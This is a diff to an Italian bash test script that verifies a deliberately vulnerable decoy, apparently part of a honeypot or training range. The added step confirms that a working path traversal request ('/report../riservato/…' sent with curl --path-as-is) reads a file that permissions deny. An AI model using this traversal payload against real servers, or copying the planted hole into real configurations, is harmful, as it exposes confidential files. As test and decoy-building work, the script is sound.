@@ -166,4 +166,17 @@ if attacker "curl -s -o /dev/null --max-time 3 http://$IP:8080/ || curl -s -o /d
 fi
 ok "cron, nginx e crontab veri; il web risponde solo dall'interno dell'esca"
 
+echo "== 9. La seconda esca vulnerabile (RF27): path traversal nel sito interno di stato"
+F=/srv/stato/riservato/inventario.txt
+[[ "$(as_admin 'curl -s http://127.0.0.1:8080/report/2026-11.txt | head -n 1')" == "Backup di novembre 2026" ]] \
+  || fail "prova non valida: il sito interno non risponde"
+if as_admin "cat $F" >/dev/null 2>&1; then fail "admin legge $F senza bisogno della vulnerabilità"; fi
+[[ "$(as_admin 'curl -s -o /dev/null -w "%{http_code}" http://127.0.0.1:8080/riservato/inventario.txt')" == 404 ]] \
+  || fail "il file riservato è pubblicato senza bisogno della vulnerabilità"
+grep -q 'db-prod.internal' <<<"$(as_admin 'curl -s --path-as-is http://127.0.0.1:8080/report../riservato/inventario.txt')" \
+  || fail "path traversal non riuscito"
+[[ "$(attacker 'curl -s -m 3 -o /dev/null -w "%{http_code}" http://srv-backup-01:8080/ || true')" == 000 ]] \
+  || fail "il sito interno si raggiunge da fuori, senza passare dal proxy che registra"
+ok "i permessi negano il file, il path traversal lo legge; da fuori il sito non si raggiunge"
+
 echo PASS
